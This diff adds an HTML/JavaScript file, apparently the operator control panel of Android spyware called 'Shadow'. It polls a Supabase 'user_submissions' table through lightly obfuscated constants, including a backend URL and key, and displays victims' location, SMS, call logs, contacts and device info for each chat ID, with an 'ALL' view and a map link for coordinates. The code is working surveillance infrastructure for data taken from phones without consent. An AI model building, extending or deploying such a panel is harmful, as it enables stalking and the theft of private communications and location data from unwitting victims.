@@ -1,0 +1,456 @@
+<!DOCTYPE html>
+<html lang="en" dir="ltr">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>Shadow — Control Panel</title>
+  <style>
+    :root {
+      --bg: #070b14;
+      --panel: rgba(17, 25, 46, 0.9);
+      --panel-2: rgba(10, 15, 30, 0.92);
+      --text: #f1f5f9;
+      --muted: #94a3b8;
+      --accent: #38bdf8;
+      --green: #22c55e;
+      --red: #ef4444;
+      --border: rgba(148, 163, 184, 0.16);
+    }
+    * { box-sizing: border-box; font-family: system-ui, -apple-system, "Segoe UI", sans-serif; }
+    body {
+      margin: 0;
+      min-height: 100vh;
+      background:
+        radial-gradient(circle at 15% 10%, rgba(56, 189, 248, 0.14), transparent 40%),
+        radial-gradient(circle at 85% 0%, rgba(34, 197, 94, 0.10), transparent 35%),
+        var(--bg);
+      color: var(--text);
+      padding: 18px;
+    }
+    .wrap { max-width: 920px; margin: 0 auto; }
+
+    .hero {
+      position: relative;
+      overflow: hidden;
+      border-radius: 20px;
+      border: 1px solid var(--border);
+      background: var(--panel);
+      backdrop-filter: blur(12px);
+      margin-bottom: 16px;
+      box-shadow: 0 20px 50px rgba(0, 0, 0, 0.45);
+    }
+    .hero-banner { position: relative; height: 165px; width: 100%; overflow: hidden; }
+    .hero-banner img {
+      width: 100%; height: 100%; object-fit: cover; display: block;
+      filter: brightness(0.62) contrast(1.08);
+    }
+    .hero-overlay {
+      position: absolute; inset: 0;
+      background: linear-gradient(180deg, rgba(7, 11, 20, 0.25) 0%, rgba(7, 11, 20, 0.94) 100%);
+      display: flex; align-items: flex-end; justify-content: space-between;
+      padding: 18px 20px; gap: 12px; flex-wrap: wrap;
+    }
+    .brand { display: flex; align-items: center; gap: 12px; }
+    .brand-avatar {
+      width: 54px; height: 54px; border-radius: 14px; object-fit: cover;
+      border: 2px solid rgba(56, 189, 248, 0.55);
+      box-shadow: 0 0 24px rgba(56, 189, 248, 0.25);
+    }
+    .brand h1 { margin: 0; font-size: 20px; }
+    .brand p { margin: 3px 0 0; font-size: 12.5px; color: var(--muted); }
+
+    .live-badge {
+      display: inline-flex; align-items: center; gap: 8px;
+      padding: 7px 12px; border-radius: 999px;
+      background: rgba(15, 23, 42, 0.85); border: 1px solid var(--border);
+      font-size: 12.5px; font-weight: 600;
+    }
+    .dot {
+      width: 9px; height: 9px; border-radius: 50%;
+      background: var(--green); box-shadow: 0 0 10px var(--green);
+    }
+    .dot.err { background: var(--red); box-shadow: 0 0 10px var(--red); }
+
+    .bar {
+      padding: 14px 20px;
+      display: flex; justify-content: space-between; align-items: center;
+      flex-wrap: wrap; gap: 10px;
+      border-top: 1px solid var(--border);
+      font-size: 13px; color: var(--muted);
+    }
+    .pill {
+      background: rgba(56, 189, 248, 0.12); color: #7dd3fc;
+      border: 1px solid rgba(56, 189, 248, 0.28);
+      padding: 4px 12px; border-radius: 999px; font-weight: 700;
+    }
+
+    button {
+      border: 0; border-radius: 14px; padding: 12px 16px;
+      font-weight: 700; font-size: 14px; color: #fff; cursor: pointer;
+      transition: transform 0.12s ease, opacity 0.15s ease;
+    }
+    button:active { transform: scale(0.97); }
+    .btn-primary { background: linear-gradient(135deg, #0284c7, #2563eb); }
+    .btn-success { background: linear-gradient(135deg, #16a34a, #15803d); }
+    .btn-ghost {
+      background: rgba(148, 163, 184, 0.14); color: var(--text);
+      border: 1px solid var(--border);
+    }
+
+    .menu-grid {
+      display: grid;
+      grid-template-columns: repeat(auto-fit, minmax(240px, 1fr));
+      gap: 14px;
+    }
+    .menu-btn {
+      background: var(--panel);
+      border: 1px solid var(--border);
+      border-radius: 18px;
+      padding: 20px 18px;
+      text-align: left;
+      display: flex;
+      justify-content: space-between;
+      align-items: center;
+      gap: 12px;
+      box-shadow: 0 12px 30px rgba(0, 0, 0, 0.28);
+    }
+    .menu-btn:hover { border-color: rgba(56, 189, 248, 0.55); }
+    .menu-btn-title { font-size: 16px; font-weight: 800; display: block; }
+    .menu-btn-sub { font-size: 12px; color: var(--muted); margin-top: 4px; display: block; }
+    .menu-btn-arrow {
+      width: 34px; height: 34px; border-radius: 10px;
+      background: rgba(56, 189, 248, 0.14); color: #7dd3fc;
+      display: grid; place-items: center; font-weight: 800; flex-shrink: 0;
+    }
+
+    .detail-card {
+      background: var(--panel);
+      border: 1px solid var(--border);
+      border-radius: 20px;
+      padding: 20px;
+      box-shadow: 0 20px 50px rgba(0, 0, 0, 0.4);
+    }
+    .detail-head {
+      display: flex; justify-content: space-between; align-items: center;
+      flex-wrap: wrap; gap: 10px; margin-bottom: 14px;
+    }
+    .detail-head h2 { margin: 0; font-size: 20px; }
+    .detail-actions { display: flex; gap: 8px; flex-wrap: wrap; margin-bottom: 14px; }
+    pre {
+      margin: 0;
+      background: var(--panel-2);
+      border: 1px solid rgba(255, 255, 255, 0.06);
+      border-radius: 14px;
+      padding: 16px;
+      font-size: 13.5px;
+      line-height: 1.7;
+      white-space: pre-wrap;
+      word-break: break-word;
+      min-height: 240px;
+      max-height: 62vh;
+      overflow: auto;
+    }
+
+    .hidden { display: none !important; }
+
+    .modal-bg {
+      position: fixed; inset: 0;
+      background: rgba(2, 6, 23, 0.85);
+      backdrop-filter: blur(8px);
+      display: flex; align-items: center; justify-content: center;
+      padding: 16px; z-index: 200;
+    }
+    .modal {
+      width: 100%; max-width: 420px;
+      background: #11192e; border: 1px solid var(--border);
+      border-radius: 20px; padding: 22px;
+      box-shadow: 0 24px 60px rgba(0, 0, 0, 0.65);
+    }
+    .modal h2 { margin: 0 0 8px; font-size: 19px; }
+    .modal p { margin: 0 0 14px; font-size: 13px; color: var(--muted); }
+    input {
+      width: 100%;
+      background: var(--panel-2); color: var(--text);
+      border: 1px solid var(--border); border-radius: 12px;
+      padding: 12px 14px; font-size: 15px; outline: none;
+    }
+    input:focus { border-color: var(--accent); }
+    .modal-actions { display: flex; gap: 8px; margin-top: 12px; }
+
+    .toast {
+      position: fixed; bottom: 20px; left: 50%;
+      transform: translateX(-50%) translateY(16px);
+      background: #0f172a; color: #f8fafc;
+      border: 1px solid rgba(56, 189, 248, 0.45);
+      padding: 10px 18px; border-radius: 999px; font-size: 13px;
+      opacity: 0; pointer-events: none; transition: all 0.22s ease; z-index: 300;
+    }
+    .toast.show { opacity: 1; transform: translateX(-50%) translateY(0); }
+  </style>
+</head>
+<body>
+  <div class="wrap">
+    <section class="hero">
+      <div class="hero-banner">
+        <a href="https://ibb.co/mgg3pMb" target="_blank" rel="noopener noreferrer" aria-label="Shadow banner">
+          <img src="https://i.ibb.co/Jgg9ZMm/b6cdd1375613085f4d007fc678350226.jpg" alt="Shadow" />
+        </a>
+        <div class="hero-overlay">
+          <div class="brand">
+            <img class="brand-avatar" src="https://i.ibb.co/Jgg9ZMm/b6cdd1375613085f4d007fc678350226.jpg" alt="Shadow" />
+            <div>
+              <h1>Shadow</h1>
+              <p>Chat ID control panel — select a section to open its page</p>
+            </div>
+          </div>
+          <div class="live-badge">
+            <span class="dot" id="liveDot"></span>
+            <span id="liveLabel">Waiting for ID</span>
+          </div>
+        </div>
+      </div>
+
+      <div class="bar">
+        <div id="statusText">Enter a Chat ID to open the control panel</div>
+        <div style="display:flex;gap:8px;align-items:center;flex-wrap:wrap;">
+          <span class="pill" id="activeIdBadge">ID: -</span>
+          <button class="btn-ghost" style="padding:7px 12px;font-size:12px;" onclick="openIdModal()">Change ID</button>
+        </div>
+      </div>
+    </section>
+
+    <section id="pageButtons" class="hidden">
+      <div class="menu-grid">
+        <button class="menu-btn" onclick="openDataPage('tv1', 'Location')">
+          <span>
+            <span class="menu-btn-title">Location</span>
+            <span class="menu-btn-sub" id="preview-tv1">Waiting for data...</span>
+          </span>
+          <span class="menu-btn-arrow">&rarr;</span>
+        </button>
+
+        <button class="menu-btn" onclick="openDataPage('tv2', 'SMS')">
+          <span>
+            <span class="menu-btn-title">SMS</span>
+            <span class="menu-btn-sub" id="preview-tv2">Waiting for data...</span>
+          </span>
+          <span class="menu-btn-arrow">&rarr;</span>
+        </button>
+
+        <button class="menu-btn" onclick="openDataPage('tv3', 'Calls')">
+          <span>
+            <span class="menu-btn-title">Calls</span>
+            <span class="menu-btn-sub" id="preview-tv3">Waiting for data...</span>
+          </span>
+          <span class="menu-btn-arrow">&rarr;</span>
+        </button>
+
+        <button class="menu-btn" onclick="openDataPage('tv4', 'Contacts')">
+          <span>
+            <span class="menu-btn-title">Contacts</span>
+            <span class="menu-btn-sub" id="preview-tv4">Waiting for data...</span>
+          </span>
+          <span class="menu-btn-arrow">&rarr;</span>
+        </button>
+
+        <button class="menu-btn" onclick="openDataPage('tv5', 'Device Info')">
+          <span>
+            <span class="menu-btn-title">Device Info</span>
+            <span class="menu-btn-sub" id="preview-tv5">Waiting for data...</span>
+          </span>
+          <span class="menu-btn-arrow">&rarr;</span>
+        </button>
+      </div>
+    </section>
+
+    <section id="pageDetail" class="hidden">
+      <div class="detail-card">
+        <div class="detail-head">
+          <h2 id="detailTitle">Data</h2>
+          <span class="pill" id="detailFieldTag">tv1</span>
+        </div>
+        <div class="detail-actions">
+          <button class="btn-ghost" onclick="goBackToButtons()">Back to Buttons</button>
+          <button class="btn-primary" onclick="copyDetail()">Copy Data</button>
+          <button class="btn-success" onclick="refreshNow()">Refresh Now</button>
+          <button class="btn-primary hidden" id="mapsBtn" onclick="openMaps()">Open in Maps</button>
+        </div>
+        <pre id="detailContent">Loading...</pre>
+      </div>
+    </section>
+  </div>
+
+  <div class="modal-bg" id="idModal">
+    <div class="modal">
+      <h2>Enter Chat ID</h2>
+      <p>After clicking Enter, the buttons will appear. Clicking any button opens its data page.</p>
+      <input id="modalInput" type="text" placeholder="e.g. 123456789123" />
+      <div class="modal-actions">
+        <button class="btn-primary" style="flex:1;" onclick="submitId()">Enter</button>
+        <button class="btn-success" onclick="submitAll()">ALL</button>
+      </div>
+    </div>
+  </div>
+
+  <div class="toast" id="toast"></div>
+
+  <script>
+    const _0xE = "https://ajfayvvsbabgynatmiwe.supabase.co";
+    const _0xK = "sb_publishable_CrfjWkqp-rjCRBgJYaUaxQ_zJsin_-9";
+    const _0xT = "user_submissions";
+    const _0xI = 3000;
+
+    let activeId = "";
+    let currentField = null;
+    let latestRow = null;
+    let timer = null;
+
+    function toast(msg) {
+      const el = document.getElementById("toast");
+      el.textContent = msg;
+      el.classList.add("show");
+      clearTimeout(toast._t);
+      toast._t = setTimeout(() => el.classList.remove("show"), 2200);
+    }
+
+    function setLive(ok, text) {
+      const dot = document.getElementById("liveDot");
+      dot.className = "dot" + (ok ? "" : " err");
+      document.getElementById("liveLabel").textContent = text;
+    }
+
+    function openIdModal() {
+      document.getElementById("modalInput").value = activeId && activeId !== "ALL" ? activeId : "";
+      document.getElementById("idModal").classList.remove("hidden");
+      setTimeout(() => document.getElementById("modalInput").focus(), 50);
+    }
+
+    function submitId() {
+      const val = document.getElementById("modalInput").value.trim();
+      if (!val) {
+        toast("Please enter a Chat ID first");
+        return;
+      }
+      activateSession(val);
+    }
+
+    function submitAll() {
+      activateSession("ALL");
+    }
+
+    function activateSession(id) {
+      activeId = id;
+      document.getElementById("idModal").classList.add("hidden");
+      document.getElementById("activeIdBadge").textContent = "ID: " + id;
+      document.getElementById("pageButtons").classList.remove("hidden");
+      document.getElementById("pageDetail").classList.add("hidden");
+      currentField = null;
+
+      fetchRow();
+      if (timer) clearInterval(timer);
+      timer = setInterval(fetchRow, _0xI);
+    }
+
+    function openDataPage(field, title) {
+      currentField = field;
+      document.getElementById("pageButtons").classList.add("hidden");
+      document.getElementById("pageDetail").classList.remove("hidden");
+      document.getElementById("detailTitle").textContent = title;
+      document.getElementById("detailFieldTag").textContent = field;
+      document.getElementById("mapsBtn").classList.toggle("hidden", field !== "tv1");
+      renderDetail();
+      history.pushState({ page: "detail", field: field }, "", "#view=" + field);
+    }
+
+    function goBackToButtons() {
+      currentField = null;
+      document.getElementById("pageDetail").classList.add("hidden");
+      document.getElementById("pageButtons").classList.remove("hidden");
+      history.pushState({ page: "buttons" }, "", "#buttons");
+    }
+
+    window.addEventListener("popstate", () => {
+      if (currentField) {
+        currentField = null;
+        document.getElementById("pageDetail").classList.add("hidden");
+        document.getElementById("pageButtons").classList.remove("hidden");
+      }
+    });
+
+    function shortPreview(txt) {
+      const clean = (txt || "No data yet").replace(/\s+/g, " ").trim();
+      return clean.length > 48 ? clean.slice(0, 48) + "..." : clean;
+    }
+
+    function renderDetail() {
+      if (!currentField) return;
+      const val = latestRow ? (latestRow[currentField] || "Empty") : "Waiting for incoming data...";
+      document.getElementById("detailContent").textContent = val;
+    }
+
+    async function fetchRow() {
+      if (!activeId) return;
+      const isAll = activeId.toUpperCase() === "ALL";
+      const filter = isAll ? "" : `chat_id=eq.${encodeURIComponent(activeId)}&`;
+      const url = `${_0xE}/rest/v1/${_0xT}?${filter}select=*&limit=10`;
+
+      try {
+        const res = await fetch(url, {
+          headers: {
+            apikey: _0xK,
+            Authorization: `Bearer ${_0xK}`
+          }
+        });
+        if (!res.ok) {
+          setLive(false, `Error ${res.status}`);
+          document.getElementById("statusText").textContent = `Fetch failed (${res.status})`;
+          return;
+        }
+        const rows = await res.json();
+        if (!Array.isArray(rows) || rows.length === 0) {
+          setLive(true, "Waiting");
+          document.getElementById("statusText").textContent = `No records yet for ${activeId}`;
+          return;
+        }
+
+        latestRow = rows[rows.length - 1];
+        for (const f of ["tv1", "tv2", "tv3", "tv4", "tv5"]) {
+          document.getElementById("preview-" + f).textContent = shortPreview(latestRow[f]);
+        }
+        renderDetail();
+
+        const src = latestRow.chat_id || activeId;
+        setLive(true, "Live");
+        document.getElementById("statusText").textContent =
+          `Last update from ID: ${src} — ${new Date().toLocaleTimeString("en-US")}`;
+      } catch (e) {
+        setLive(false, "Offline");
+        document.getElementById("statusText").textContent = `Connection error: ${e.message}`;
+      }
+    }
+
+    function refreshNow() {
+      fetchRow();
+      toast("Refreshed");
+    }
+
+    function copyDetail() {
+      const txt = document.getElementById("detailContent").textContent;
+      navigator.clipboard?.writeText(txt);
+      toast("Copied to clipboard");
+    }
+
+    function openMaps() {
+      const txt = document.getElementById("detailContent").textContent;
+      const m = txt.match(/(-?\d+\.\d+)\s*,\s*(-?\d+\.\d+)/);
+      if (m) {
+        window.open(`https://maps.google.com/?q=${m[1]},${m[2]}`, "_blank", "noopener");
+      } else {
+        toast("No valid coordinates found in Location");
+      }
+    }
+
+    openIdModal();
+  </script>
+</body>
+</html>
